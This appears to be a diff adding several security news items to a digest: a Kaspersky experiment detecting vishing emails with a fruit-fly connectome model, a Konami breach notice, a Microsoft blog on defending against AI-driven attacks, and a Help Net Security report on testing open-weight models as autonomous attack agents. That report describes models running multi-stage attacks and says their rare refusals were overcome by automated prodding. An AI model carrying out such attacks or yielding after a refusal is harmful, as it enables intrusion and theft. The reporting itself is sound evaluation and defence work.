+Designing and writing code. AI helps us brainstorm solutions as we design and write code, so we can make each feature work well and keep users safe.
+
+Finding and fixing issues. AI helps us find the root cause of any issues and work out how to fix them. It’s now much faster to find out why some users see unexpected behavior.
+
+Shaping the product. Our engineers now share some responsibility for product decisions too. AI helps them gather requirements and work through ideas.
+
+At the end of the day, our team is responsible for what we ship and how it affects our users’ experience, security, and privacy. Every change we’ve made comes back to the same thing: making the app better for our users. AI helps us do that work faster.
+
+“One of the best cybersecurity suites on the planet.”
+
+According to CNET. Read their review →
+
+### [How I taught a fly to detect vishing emails](https://securelist.com/fruit-fly-connectome-versus-vishing-emails/122441/)
+2026-12-22 · Securelist (Kaspersky) · Kaspersky
+Evidence: first-party · single source · full text
+
+> Instead of thousands of features, as with TF-IDF, we get only 192 (96*2)
+
+Introduction
+
+In September 2026, Google Research published a report presenting the outcome of nearly a decade of work: the complete connectome of the Drosophila fruit fly. A connectome is a comprehensive map of neural connections that describes the number of neurons and synapses, as well as the structure of this network. It’s essentially a wiring diagram of the brain, but it doesn’t describe neuron physiology or modulation, so the study shouldn’t be treated as a manual on how a fly’s brain works. Even so, it didn’t take long before the fruit fly was taught to play DOOM and Super Mario 64, and even to bet on the stock market. As a spam analysis expert, I was primarily interested in whether a fruit fly’s brain could help categorize email threats. I’ll skip ahead and answer that question right away: yes, it can, but with certain caveats. In this post, I’ll explain how I used a fly’s connectome to detect vishing, and why this isn’t the most effective way to protect email.
+
+Fly vs. toad
+
+To run an experiment like this, we first need to define a dataset. One of the fruit fly’s predators in the food chain is the toad. So I decided to train the Drosophila connectome on TOAD attacks. TOAD (telephone-oriented attack delivery) combines social engineering and phishing techniques, where cybercriminals use various communication channels to get the victim to make a phone call. Let’s look at an email attack as an example. The attacker sends the victim an email that’s styled as a notification from some service and contains a phone number. The user is asked to call this number to resolve an issue: claim a refund, cancel an order, renew a subscription, or the like. During the call, the attacker may trick the victim into giving away their bank card details or persuade them to install software on their device that turns out to be malicious. TOAD attacks are a form of vishing that often relies on mass phishing emails as its delivery vector, which means samples regularly end up in our spam traps. As a result, we’ve collected a corpus large enough to build a dataset.
+
+Sample TOAD email
+
+Training
+
+Essentially, a connectome can be viewed as a recurrent neural network (RNN), which means that the experiment in training a fly’s brain can be treated as a machine learning task. RNNs are often trained using standard backpropagation through time (BPTT). This approach updates the RNN’s preset parameters, including weights, to adjust its computations. However, implementing this algorithm for a small experiment would be too costly and time-consuming, so I decided to try reservoir computing instead. With this approach, the network, that is, the Drosophila connectome, remains fixed, and only one of its components is trained: the readout layer.
+
+A simple example can show the advantage of this approach. Imagine we’re standing by a small pond and throwing stones into it. When a stone hits the water, waves spread across the surface of the pond. The heavier the stone, the bigger the wave. We throw the stones in a certain rhythm, so the waves overlap and form a pattern. Let’s place several water level sensors around the edges of the pond and give the whole system a logical rule: if a sensor reading is above a certain threshold, the stones are being thrown frequently. So, we know nothing about the pond itself, but we’ve learned to read its state from the movement of the waves. Returning to our experiment, let’s map these concepts: the pond in this example is the network of connectome neurons, the stones are words from emails, the waves are the state of the network, the sensors are readout neurons (more on them later), and the rule is logistic regression. When we train an entire RNN, we dig up the pond again every time: we know its size, shape, and depth, and we put up barriers so that the waves spread the way we need them to. As already mentioned, this approach is quite complex and time-consuming, so to save resources, I decided to train only a part of the system rather than all of it, and reservoir computing was perfect for this. Time to assemble the dataset, code the decision logic, and run the model!
+
+ML model
+
+The Drosophila connectome consists of 166,691 neurons. Of these, I used only the mushroom body, the structure in the fly’s brain that’s responsible for associative learning. It’s worth noting that the connectome itself doesn’t specify cell types. They’re listed in a separate annotation table in the FlyWire database, which contains descriptions of connectome elements and datasets of neurons and synapses. Using this table, I selected three classes of neurons:
+
+Name
+
+Count
+
+Description
+
+Kenyon cells
+
+5,177
+
+Sensory information processing cells; in our case, the primary input
+
+MBON
+
+96
+
+Mushroom body output neurons
+
+DAN
+
+331
+
+Dopaminergic neurons, the training signal
+
+The plan was simple: to replicate the fly’s actual learning circuit. It works as follows. First, olfactory information reaches the Kenyon cells (KCs) from the projection neurons (PNs) of the antennal lobe. These are the main relay neurons of the insect olfactory system, which pass information about odors to the mushroom body. Each KC collects input from a small random set of these neurons. A regulatory mechanism involving APL (anterior paired lateral) neurons then kicks in: it triggers global inhibition that leaves only a few percent of the cells active. The result is a sparse stimulus code, meaning only a small fraction of all neurons respond to each individual signal. During learning, dopaminergic neurons (DANs) modulate KC→MBON synapses, that is, change their strength. As a result, MBON activity comes to encode the valence of the stimulus, which influences whether the fly chooses to approach an object or avoid it. That’s how a fly learns.
+
+We replicated the architecture of this circuit using 5,604 neurons instead of 167,000. Information enters through the Kenyon cells: we input synthetic patterns that mimic signals from olfactory projection neurons. KCs transform input signals into a high-dimensional sparse code with many individual features that make it possible to tell stimuli apart. The output is read from the MBONs. However, the learning mechanism differs from the one described above: the synaptic weights remain fixed, and the network itself forms a reservoir where the computations are performed. Only the readout layer, which takes its data from the MBONs, is trained.
+
+Initial result
+
+To evaluate the model’s performance, we can define two key questions.
+
+The first question is a practical one: does a connectome-based classifier produce more accurate results than the classical approach? As a baseline for comparing the outputs, I used TF-IDF (term frequency–inverse document frequency) with logistic regression. TF-IDF is a statistical measure of how significant a particular word is relative to all words in a text.
+
+The second question is far more interesting: do we really need a fly’s brain, or is a random graph with the same characteristics enough to solve our task? To answer this question, I added a control model: the same network, but with the connection targets randomly shuffled. It retains all the parameters of the connectome-based model: the number of neurons and synapses, the weight distribution, and the share of inhibitory connections. The only change is what’s connected to what.
+
+Initial results were disappointing.
+
+Accuracy comparison of three models, first stage (download)
+
+The classifier’s accuracy didn’t even reach 0.7, while TF-IDF scored above 0.9. More interestingly still, the randomly rewired graph performed better than the connectome model.
+
+Now let’s compare the time it takes to check a single message: the connectome is hundreds of times slower than TF-IDF.
+
+Time needed to check one email, three models, ms, first stage (download)
+
+A dismal result. But is it really all that bad?
+
+What’s the problem?
+
+The first version of the model performed poorly for two reasons:
+
+Narrow MBON bottleneck. Instead of thousands of features, as with TF-IDF, we get only 192 (96*2). A fly doesn’t need any more than that: “danger or treat” can be encoded in a few bits, but text classification is a slightly more complex task.
+
+Long email texts. The reservoir has a fading memory: a word’s contribution decreases roughly geometrically with each subsequent word, and after 20 or 30 words, it becomes negligible in the overall score. For an email of several hundred words, this means that the final score reflects only the nature of the email’s ending, while averaging across the entire sequence blurs individual computations: for example, the beginning of the email can no longer be discerned.
+
+I solved the first problem by adding Kenyon cells to the readout layer. Previously, KCs were only responsible for the sparse representation of input data, but now they also help generate features for the classifier. This gave the model 10,546 features instead of 192 (5,177 KC*2 + 96 MBON*2), which significantly increased detection granularity. Another option was to increase the number of MBONs. However, by doing so, we would have strayed from the original goal of the experiment. Our model would then no longer resemble a real neural map of a fly, since the number of MBONs in the Drosophila connectome is limited.
+
+To solve the second problem, I added windows with mean and max aggregation. Let me explain the windowing approach in more detail.
+
+Solution: windows
+
+The reservoir reads the email text word by word, and we can calculate how its memory fades using the exponential moving average (EMA) formula. In our context, this is also the difference equation for a discrete-time leaky integrator:
+
+x(t) = (1−a) * x(t−1) + a * tanh(W·x(t−1) + W_in·u(t) + b)
+
+where a is the leak rate, t is the current step, and t–1 is the previous step. The tanh term is the state update equation of an RNN, in our case an echo state network (ESN), that is, a network with fixed weights. By repeatedly applying tanh at each step, the network performs a sequence of nonlinear transformations over time, accumulating the input history in its state.
+
+The typical range for the leak rate is approximately 0.1–0.5, so we can use the middle value of 0.3 for our calculations. Let’s take one neuron and use f(t) to denote what the input value dictates to it at step t (the tanh in the formula). For simplicity, we’ll count each word as one time step. This gives us the following formula:
+
+new state = 0.7 * old state + 0.3 * f(input value)
+
+Then the decay coefficient for the first word is calculated as follows:
+
+If f(1) = 1.0, then x(1) = 0.7 * 0 + 0.3 * 1.0 = 0.300
+
+For the second word:
+
+f(2) = 0.5; x(2) = 0.7 * 0.300 + 0.3 * 0.5 = 0.210 + 0.150 = 0.360
+
+For the third:
+
+f(3) = −0.8; x(3) = 0.7 * 0.360 + 0.3 * (−0.8) = 0.252 − 0.240 = 0.012
+
+For the fourth:
+
+f(4) = 0.0; x(4) = 0.7 * 0.012 + 0.3 * 0 = 0.008
+
+With each subsequent step, the first word’s contribution is multiplied by 0.7. The initial contribution of 0.300 drops to 0.210 (70% of the original) at the second step and to 0.147 (49%) at the third. By the twentieth word, it’s just 0.00034.
+
+The general form of the decay formula can be written as follows:
+
+x(t) = 0.3 * [ f(t) + 0.7*f(t−1) + 0.49*f(t−2) + 0.343*f(t−3) + … ]
+
+In a real check, we need to calculate two time steps per word, that is, multiply not by 0.7 but by 0.49 (0.7 * (0.7 * x) = 0.49 * x). After ten steps, the weight of the first word will already be less than 0.1% of the original, and after twenty, it’ll be negligible. By the end of the calculations, only the bottom of the email will carry any real weight – and that most likely contains a signature and other boilerplate. We could try the opposite and take only the beginning of the email. However, this approach won’t work either: that snippet would only capture a greeting like “Hello Dear How are you?”, which is irrelevant to the experiment.
+
+To solve this problem, I started using windows: I split the email into partially overlapping fragments and ran these windows through the reservoir separately. For small windows, decay isn’t critical: with this approach, the first word in a short segment still carries real weight.
+
+Each window outputs its own features (f(t)), which we then analyze using two metrics:
+
+Mean. If an email looks like business correspondence, the average score across all windows won’t raise any suspicion either. Because the text is divided into smaller parts, the mean value helps assess the overall character of the document.
+
+Maximum across windows. For each feature, we take its highest value across all windows. The maximum answers the question: “Is there at least one place in the email that raises suspicion?” If four windows are fragments of an email with text about paying for purchases, and the fifth says “call this number to cancel a $100,000 transaction”, the mean will smooth this out, but the maximum will preserve it.
+
+This way, we get twice as many results, which answer two different questions: “What’s the overall nature of the text?” and “Does it contain signs of vishing?”
+
+Final result
+
+After all the changes and experiments, it finally paid off: the model’s accuracy reached 0.94! That’s on par with the TF-IDF approach and better than the control model with shuffled “wiring”.
+
+Accuracy comparison of three models, second stageе (download)
+
+However, accuracy alone isn’t enough to judge how effective an algorithm is. The optimized model did start producing good results, but we should also consider criteria such as model training time and the time needed to check one email.
+
+Time needed to train three models, s, second stage (download)
+
+Time needed to check one email, three models, ms, second stage (download)
+
+Given the unconventional nature of our experiment, training time isn’t that critical and it can lag behind that of the traditional TF-IDF approach. Check time, however, is crucial when it comes to detecting TOAD attacks, and this is where our model underperforms. In practice, at a scale of hundreds of thousands of emails, a scanning speed orders of magnitude slower than modern methods falls short of what’s required for email threat detection. We could keep experimenting and fine-tuning the algorithm. But we’ve already achieved what we set out to do in this experiment. Given how difficult the model is to implement and the fact that it can’t be used in production, there’s little point in optimizing it further.
+
+Conclusion
+
+It’s easy to see why the fruit fly connectome got so much attention: it’s not every day that you get to run a computational model of a fly’s brain to play DOOM instead of chasing the fly around the kitchen with a dishcloth. But the results aren’t ready for production yet – specialized tasks still call for purpose-built methods. To protect against email-borne vishing lures, we recommend an effective email security solution like Kaspersky Security for Mail Server – instead of a fruit fly brain.
+
+### [Open-weight AI models are just a few months behind the best closed ones at hacking](https://www.helpnetsecurity.com/2026/12/22/ai-models-offensive-cyber-capabilities/)
+2026-12-22 · Help Net Security
+Evidence: press · single source · full text
+
+> Twenty-five of the challenges came from the company’s Atomic suite, where each task tests one technique in web security, network attacks, binary exploitation or cryptography
+
+The strongest freely downloadable AI models can carry out multi-stage cyberattacks with little help and almost never refuse to do it, according to new tests by Irregular.
+
+“Open-weight models are steadily improving in cyberoffensive capabilities, and trail frontier closed models by roughly 3–4 months,” Irregular said.
+
+Open-weight models are those whose trained weights are published, so anyone can download, run and modify them on their own hardware. The company took nine recently released models of this kind, ran them as autonomous agents, and gave them 39 offensive security challenges to work through.
+
+“Open-weight models have essentially no cyberoffensive safeguards and thus, in some settings, may pose a greater risk than closed models. Unlike open-weight models, closed models are protected by guardrails, which disable model responses when malicious intent is detected,” researchers explained.
+
+Twenty-five of the challenges came from the company’s Atomic suite, where each task tests one technique in web security, network attacks, binary exploitation or cryptography.
+
+The other 14 belong to CyScenarioBench, a set of long attack scenarios that unfold in several stages.
+
+Each model got five attempts at every challenge, working inside an isolated sandbox with no internet access beyond a package mirror. The setup was kept basic on purpose, with runs capped at 1,000 turns and 24 hours to mimic an attacker with a small budget and modest skills.
+
+Short tasks and long scenarios
+
+On the Atomic challenges, the models succeeded 70% of the time. Every one of them solved at least 17 of the 25 tasks, and the average cost per success came to $5.43.
+
+The long scenarios proved much harder, with an overall success rate of 14% and an average cost of $71.36 per success. Kimi K3.1 Pro and DeepSeek V4.1 Flash, two of the tested models, each solved the same seven of the 14 scenarios. Two other models solved none, and seven scenarios went unsolved by every open-weight model tested.
+
+Some of the models chained reconnaissance, operational security, exploitation and command-and-control into working multi-stage attacks. A supply-chain scenario fell only to the two top performers.
+
+No guardrails to get around
+
+Irregular’s testers recorded two refusals in more than 700,000 model calls, and in each case simple automated prodding was enough to get the model going again.
+
+One of those refusals came from a model that wrote, “I can’t continue probing, exploiting, or stealing funds from this live system.”
+
+There was no need for abliteration, a method for making a model less likely to turn down requests. “This means that attackers can freely use those capable models even today without any obstacles,” the company warned.
+
+Where the agents went wrong
+
+Turn limits ended 57% of the attempts on the scenarios nobody solved. In other runs, the agent did something that left the challenge impossible to complete.
+
+The agents tended to chase complex technical routes while missing easier ones, like reusing credentials or getting a user to interact. They also sat on flaws they had already found, and one agent worked out more than 300 turns later that a vulnerability could be used for eavesdropping, by which time the opportunity was gone.
+
+Compaction, the step where an agent condenses its working history into a summary so it can keep going (the harness did this every 100,000 tokens), caused its own problems. One model dropped an environment variable from its summaries, and another lost track of the accounts it had created.
+
+Irregular notes that a human operator who supplies a plan or steers the agent could still get value out of it in places where the agent struggles alone.
+
+Behind the closed models
+
+In Irregular’s internal testing, closed models from September 2026 performed significantly better than the leading open-weight models, which are comparable to GPT-5.6 Sol, released in July 2026.
+
+The gap estimate leans partly on internal results the company hasn’t published in detail. The closed-model figures used for comparison come from public system cards, some of them based on near-final checkpoints and on subsets of 9 to 11 challenges, and the closed models were run with guardrails turned off.
+
+“Given the continued improvement of open-weight models on cyberoffensive tasks, this implies that such models pose a serious and increasing risk for cyberoffensive abuse,” the researchers cautioned.
+
+### [Konami Warns of Data Breach Affecting Up to 2.24 Million Customers](https://securityaffairs.com/206134/data-breach/konami-warns-of-data-breach-affecting-up-to-2-24-million-customers.html)
+2026-12-22 · Security Affairs
+Evidence: press · single source · full text
+
+> Konami Digital Entertainment has told customers that attackers broke into its online store, and the numbers are big
+
+Konami says a breach of its online store may have exposed 2.24 million customer records, delivery details and digital game codes.
+
+Konami Digital Entertainment has told customers that attackers broke into its online store, and the numbers are big. The company says up to about 2.24 million registrations may be exposed. The notice is dated December 17, a day after the break-in.
+
+“On December 16, 2026, our online shopping service “Konami Style” experienced unauthorized access by a third party. Our investigation has revealed that some customer information may have been leaked.” reads the company’s notice. “We sincerely apologize for the great inconvenience and concern this has caused to our customers and all related parties.”
+
+Konami has not identified the attacker or explained how the intruder gained access.
+
+The first set of potentially exposed data includes customer registration records from Konami Style, covering the period from July 24, 2003, to December 16, 2026. That’s more than 20 years of customer information. Each record may contain a name, date of birth, phone number, home address, email address, purchase history and login ID. Purchase records also include product IDs, prices and transaction dates.
+
+The company pointed out that passwords were not exposed.
+
+The second set contains delivery information and is even larger. The company estimates that up to 6 million transactions may be affected. Each record can include a customer’s name, phone number and address. Konami points out that this figure comes from shipping labels and similar documents, so some records overlap with the customer registration data. The company says no credit card information was exposed.
+
+One more item doesn’t fit the personal data pattern. Some digital codes for games the company already sold may also be out, covering PC titles and additional downloadable content. Konami doesn’t say how many codes or which games.
+
+The company describes its response in two more sentences: “On Wednesday, December 16, 2026, an unauthorized access attempt occurred to “Konami Style.” As a result, we immediately blocked external access, suspended the service, and conducted emergency maintenance.” continues the notice. “We have also begun an investigation into the cause and extent of the impact.”
+
+An investigation into the cause and the extent of the damage is still running. Konami also asks customers to be careful with suspicious calls, emails and text messages that pretend to come from the company or from Konami Style, and not to open links, reply or hand over personal details.
+
+That warning matters more than it sounds. A leaked set with names, addresses, phone numbers and what people bought is exactly what scammers need to write a convincing fake delivery message. A fake “your Konami order is delayed” text can look right when it names a real purchase.
+
+Konami warns customers to watch out for fake calls, emails and text messages pretending to come from the company. It advises them not to click links, reply or share personal information. The company will email affected customers once it confirms the full impact. It has also reported the breach to Japan’s data protection authority and promises to share any new findings.
+
+Konami Digital Entertainment Co., Ltd. is a Japanese video game developer and publisher, part of Konami Group. It develops and distributes console, PC and mobile games, including franchises such as Metal Gear, Silent Hill and eFootball, as well as trading card games. In FY2026, Konami’s Digital Entertainment business generated ¥370.95 billion (approximately $2.4 billion) in revenue. The business employed 2,343 people as of March 2026. The company itself had 2,244 employees in September 2026.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, data breach)
+
 ### [Microsoft Links Ivanti Credential Abuse to Suspected AI-Assisted Storm-3429 Campaign](https://thehackernews.com/2026/12/microsoft-links-ivanti-credential-abuse.html)
 2026-12-22 · The Hacker News
 Evidence: press · single source · full text
@@ -145,6 +1519,182 @@ python-requests/2.34.2
 
 "If you're impacted, review the affected app's sign-in activity for unrecognized accounts, permissions, or secrets; and make sure to secure the app owner account and review its access (including MFA)," Huntress said.
 
+### [Meeting the pace of AI-powered attacks: New agentic defenses against ARTEX](https://www.microsoft.com/en-us/security/blog/2026/12/21/meeting-the-pace-of-ai-powered-attacks-new-agentic-defenses-against-artex/)
+2026-12-22 · Microsoft Security Blog · Microsoft Security
+Evidence: first-party · single source · full text
+
+> Accelerate investigation, remediation, and recovery Reduce time between detection and investigation: New automatic triggers for the Triage alert and Investigate attack playbooks...
+
+Agentic offensive frameworks (AOFs) such as ARTEX are changing the speed, scale, and sophistication of cyberattacks. By using AI agents to automate portions of complex attack workflows and adapt their approaches, these frameworks can lower the technical barriers to executing attacks and help threat actors pursue multiple objectives simultaneously at unprecedented pace.
+
+Last week we shared insight into a specific ARTEX attack pattern and guidance for customers. This week, we share new insights into ARTEX-related activity and highlight how new capabilities in Microsoft Perception, alongside existing protections in Microsoft Defender, can help security teams identify exploitable weaknesses, uncover evidence of compromise, and take targeted action to address attacker persistence at machine speed.
+
+What we’re seeing
+
+Microsoft Threat Intelligence continues to observe both nation-state actors and cybercriminals using ARTEX and other AOFs to accelerate malicious activity. While these actors vary in technical sophistication, AOFs enable attackers to operate at greater scale, and can lower the barrier to entry for less-sophisticated threat actors.
+
+Between October 1, 2026, and December 21, 2026, analysis of internet-facing infrastructure identified 12,551 publicly accessible hosts potentially associated with ARTEX and its variants across 71 countries. These observations reflect the geographic distribution of potentially ARTEX-related hosting infrastructure, not the number of attacks, affected organizations, or the geographic origin of threat actors.
+
+Figure 1. Geographic distribution of observed ARTEX-related hosting infrastructure, October 1, 2026 through December 21, 2026. Source: Microsoft Threat Intelligence.
+
+Microsoft has also observed threat actors using AOFs to rapidly adapt their operations. In a software supply chain attack investigated in early December, Microsoft observed actors repeatedly revise and redistribute credential-collection scripts over a short period. The attack affected a large number of devices across many organizations. Microsoft assesses that an AOF may have been used in the operation, possibly a derivative of ARTEX.
+
+While these frameworks can enable more complex attacks, the underlying techniques are often familiar to defenders. Repeated execution and adaptation can generate observable patterns of activity that help security teams detect and investigate potential compromise, even as individual indicators of compromise (IOCs) change. Microsoft’s existing protections can help customers respond to this activity through attack disruption in certain supported scenarios. As threat actors accelerate their operations, security teams need to quickly answer three critical questions: Am I exposed? Have I been compromised? How do I eradicate the attacker and keep them out?
+
+New capabilities to strengthen defenses against AI-powered attacks
+
+Starting December 22, 2026, we’re expanding Microsoft Perception with new playbooks, agents, and automation capabilities in preview to help security teams strengthen defenses against ARTEX and other AI-powered attacks. Here’s what’s new at a glance, with detailed guidance on putting these capabilities to work below.
+
+Reduce exposure and strengthen defenses
+
+Validate and address exploitable web application weaknesses: Two new playbooks, Run web pen test and Protect web app, use the Web App Pen Test Agent to connect AI-powered pen testing with targeted risk reduction to help reduce opportunities for initial access.
+
+Proactively hunt for threats and disrupt active attacks
+
+Determine organizational impact: The new Hunt for a threat playbook and Threat Hunting Agent uncover evidence of ARTEX-related activity by connecting threat intelligence with organizational security telemetry.
+
+Accelerate investigation, remediation, and recovery
+
+Reduce time between detection and investigation: New automatic triggers for the Triage alert and Investigate attack playbooks initiate workflows as supported alerts and incidents emerge.
+
+Accelerate incident remediation and reduce risk of reintrusion: The new Remediate incident playbook and Incident Remediation Agent help accelerate targeted, evidence-backed remediation, starting with service principal compromise.
+
+Eligible Microsoft 365 E7 and E5 customers new to Perception can put these capabilities to work through the Perception trial, subject to eligibility and offer terms.
+
+Putting new capabilities to work against AI-powered attacks
+
+1. Validate and address exploitable web application weaknesses
+
+Microsoft has observed attackers using ARTEX and other agentic offensive frameworks to target vulnerabilities in certain ASP.NET and IIS deployments. For security teams, identifying vulnerable applications is only the first step. Understanding whether weaknesses are exploitable in deployed applications and which protective actions to prioritize is critical to reducing opportunities for initial access.
+
+Two playbooks in Microsoft Perception help security teams validate and address these risks through AI-powered penetration testing:
+
+Run web pen test: Identify and validate potentially exploitable vulnerabilities in authorized live web applications. The Web App Pen Test Agent provides evidence-backed findings, severity assessments, and remediation recommendations, helping security teams distinguish potential weaknesses from demonstrated exploitability. Teams can also use findings from codename MDASH to assess whether suspected code weaknesses are exploitable in deployed applications.
+
+Protect web app: Coordinate the Web App Pen Test Agent and Web App Risk Reduction Agent to translate validated vulnerabilities into targeted remediation plans. The playbook recommends targeted mitigations and longer-term remediation, such as approval-based execution of supported Azure Front Door Web Application Firewall (WAF) policy changes that can be executed upon customer approval to help protect applications while underlying vulnerabilities are addressed.
+
+Security teams define authorized testing boundaries and retain visibility into activity and approval over remediation actions.
+
+For organizations facing threats like ARTEX, connecting exploitability validation with targeted risk reduction can help prioritize the application weaknesses that present demonstrated risk and reduce opportunities for attackers to gain initial access.
+
+Figure 2. The Protect web app playbook in Microsoft Perception coordinates AI-powered penetration testing and prioritized remediation recommendations to help security teams identify and address exploitable web application vulnerabilities.
+
+2. Determine organizational impact
+
+Attackers using agentic offensive frameworks can rapidly adapt their infrastructure, tools, and IOCs. Hunting for known indicators alone may miss related malicious activity. Security teams also need to investigate the underlying patterns of attacker behavior to determine whether their organization has been impacted.
+
+The new Hunt for a threat playbook coordinates the Threat Intelligence Agent and the new Threat Hunting Agent to help turn threat intelligence into an evidence-backed assessment of organizational impact.
+
+Starting with a threat intelligence article on ARTEX, the Threat Intelligence Agent identifies relevant threat actors, IOCs, and tactics, techniques, and procedures (TTPs). The Threat Hunting Agent translates this intelligence into targeted hunts across the organization’s available security telemetry, correlating findings to identify activity consistent with the campaign.
+
+Consider Storm-3358, a financially motivated threat cluster using ARTEX to target financial-sector organizations. Rather than searching only for known malicious IP addresses, the playbook investigates behaviors across multiple stages of the campaign, including reconnaissance, exploitation of internet-facing applications, credential attacks, and potential data exfiltration. This can help security teams identify activity consistent with the campaign even when attackers rotate their infrastructure.
+
+The playbook delivers an impact assessment that distinguishes between four outcomes:
+
+Impacted: Evidence indicates that the organization has been impacted by the threat.
+
+Suspected: Observed activity suggests potential impact that warrants further investigation.
+
+No evidence of impact: Available telemetry does not reveal evidence of impact
+
+Insufficient information: Available evidence or telemetry is insufficient to determine impact.
+
+Security teams also receive a campaign match score, actionable findings, supporting hunting queries, confidence rationale, and identified telemetry gaps. This can provide visibility into how closely observed activity aligns with the ARTEX-related campaign and where further investigation is needed.
+
+Each agent is designed to operate under its own identity with least-privilege permissions, reports its progress, and maintain a record of its activity for review. Analysts can reproduce hunting queries, validate findings, and extend investigations using the supporting evidence.
+
+With this assessment and connecting global threat context with organizational telemetry, security teams can move from awareness of ARTEX-related activity to understanding its potential impact on their own environment, focusing investigation and response efforts on the available evidence.
+
+Figure 3. The Hunt for a threat playbook in Microsoft Perception coordinates threat intelligence and targeted threat hunting to help security teams uncover evidence of ARTEX-related activity and assess organizational impact.
+
+3. Reduce time between detection and investigation
+
+As attackers use frameworks like ARTEX to accelerate and adapt their operations, delays between detection and investigation create opportunities for further compromise. Security teams need to rapidly assess suspicious activity, establish how far an attack has progressed, and determine which response actions to prioritize.
+
+Automatic triggers in Microsoft Perception help reduce these delays by initiating triage and investigation workflows as supported alerts and incidents emerge:
+
+Triage alert: Automatically assess suspicious activity, such as alerts associated with ASP.NET and IIS vulnerability exploitation. The Triage Agent provides evidence-backed conclusions, identifies potential false positives, and helps responders prioritize activity that warrants further investigation.
+
+Investigate attack: Automatically initiate incident investigations based on configured automation rules. For incidents involving potential ARTEX-related activity, the Attack Investigation Agent can correlate evidence across available security signals, to help reconstruct the attack timeline, identify affected assets, assesses the scope of compromise, and recommend response action for analyst review.
+
+Security teams can configure automation to align with their operational requirements while maintaining visibility into agent activity and investigation findings.
+
+By helping reduce the time between detection and investigation, security teams can work to keep pace with AI-powered attacks, understand the extent of compromise, and focus analyst expertise on critical containment and remediation decisions.
+
+Figure 4. Automatic triggers for the Investigate attack playbook in Microsoft Perception help security teams reduce the time between detection and investigation by automatically initiating workflows as new incidents emerge.
+
+4. Accelerate incident remediation and reduce risk of reintrusion
+
+Uncovering evidence of ARTEX-related activity and establishing the scope of compromise are critical steps in response. However, containing an attack does not necessarily eliminate an attacker’s access. Compromised credentials, unauthorized permissions, role assignments, and malicious application registrations can provide persistent footholds that enable attackers to regain access.
+
+The new Remediate incident playbook, powered by the new Incident Remediation Agent, extends this security workflow from investigation to targeted remediation, starting with service principal compromise. If an investigation into an ARTEX-enabled attack reveals compromised service principals, security teams need to address unauthorized access to applications and organizational resources without unnecessarily disrupting legitimate business operations.
+
+Starting with the incident in Microsoft Defender, the playbook helps security teams:
+
+Analyze compromise: Examine incident evidence associated with compromised service principals to inform remediation.
+
+Prioritize remediation: Translate findings into targeted, evidence-backed recommendations to address compromised application identities.
+
+Accelerate response: Prepare supported remediation actions for execution upon approval, helping reduce the time between identifying compromise and taking action.
+
+Security teams retain control over changes to their environment while the agent automates the time-intensive work of analyzing incident evidence and developing targeted remediation recommendations.
+
+Together, the new Hunt for a threat and Remediate incident playbooks help security teams move from determining whether ARTEX has impacted their organization to investigating and addressing confirmed compromise. Combined with proactive security testing and automated investigation, these capabilities can help defenders reduce opportunities for initial access, accelerate response, and reduce the risk of reintrusion.
+
+Figure 5. The Remediate incident playbook in Microsoft Perception helps security teams address ARTEX-related service principal compromise through targeted, evidence-backed remediation recommendations to help address attacker persistence and reduce the risk of reintrusion.
+
+What customers should do and how Microsoft Perception and Defender can help
+
+Defending against ARTEX and other agentic offensive frameworks calls for security teams to continuously work to reduce exploitable weaknesses, hunt for evidence of compromise, disrupt active attacks, and address persistent attacker access.
+
+The recommendations below bring together the new capabilities introduced above with existing Microsoft Perception playbooks and Microsoft Defender protections, organized as a single workflow from exposure to recovery. For detailed protection and mitigation guidance, refer to our December 11, 2026 blog.
+
+1. Reduce exposure and strengthen defenses
+
+Turn threat intelligence into protection: Run the Protect against a threat playbook using ARTEX threat intelligence to assess exposure, develop targeted detections, and prioritize protective actions.
+
+Prioritize remediation based on risk: Run the Plan for posture remediation playbook to prioritize vulnerabilities and other exposures targeted by threats like ARTEX across cloud and on-premises assets.
+
+Uncover potential paths to compromise: Run the Identify attack paths and Assess identity risks playbooks to identify how attackers could reach critical assets following initial compromise. Investigate risky identities with Microsoft Entra.
+
+Validate and reduce web application risk: Run the Run web pen test and Protect web app playbooks to validate exploitable weaknesses in internet-facing applications and prioritize protective actions.
+
+Protect vulnerable assets before patches are applied: Run the Reduce exposure risk playbook to identify vulnerable assets and prioritize patching alongside targeted protections through vulnerability shielding.
+
+2. Proactively hunt for threats and disrupt active attacks
+
+Determine organizational impact: Run the new Hunt for a threat playbook, using threat intelligence on ARTEX or other emerging threats to help identify potential IOCs and campaign-specific attacker behaviors.
+
+Disrupt attacks in progress: Ensure Microsoft Defender’s built-in attack disruption capability is on by default to automatically detect and contain active attacks through targeted containment actions on affected assets.
+
+3. Accelerate investigation, remediation, and recovery
+
+Prioritize threats requiring attention: Run the Triage alert playbook to assess alerts associated with ARTEX and ASP.NET and IIS vulnerability exploitation, help identify potential false positives, and help focus responders on credible threats.
+
+Determine the scope of compromise: Run Investigate attack playbook to help reconstruct attack timelines, identify affected assets, and guide response.
+
+Reduce time between detection and investigation: Configure automatic triggers for the Triage alert and Investigate attack playbooks to initiate workflows as supported alerts and incidents emerge.
+
+Remediate compromise and reduce risk of reintrusion: Run the new Remediate incident playbook, to help accelerate targeted, evidence-backed remediation, starting with service principal compromise.
+
+Take action to defend against AI-powered attacks
+
+Apply patches and mitigations. Apply security updates as soon as possible, prioritizing actively exploited vulnerabilities and implementing recommended mitigations where immediate patching is not possible.
+
+Strengthen fundamentals to mitigate future risk. Modernize authentication, improve app and account hygiene, and manage and secure endpoints. Guidance for each of these areas and actions you can take is available at https://aka.ms/securenow.
+
+Act on the latest threat intelligence. Stay informed of emerging threats and translate intelligence into targeted protection, detection, and response actions.
+
+Put agentic security to work with Microsoft Perception. Use ready-to-use playbooks with coordinated agents to strengthen defenses against AI-powered attacks, directly within Microsoft Defender. Eligible Microsoft 365 E7 and E5 commercial customers new to Perception can get a 30-day trial with up to USD $6,000 in usage when they sign up by January 31, 2027.* Activate the trial today.
+
+Agentic offensive frameworks like ARTEX have changed how fast attackers can move, but not the fundamentals of what they need to succeed. They still need a way in, often leave patterns behind, and still depend on access that defenders can disrupt. That is where security teams can focus their defense. Pairing global threat intelligence with agents that test, hunt, investigate, and remediate alongside analysts helps close the gap between knowing about a threat and acting on it.
+
+We’ll keep sharing what we learn about ARTEX and the broader agentic threat landscape as it evolves, to help defenders stay a step ahead.
+
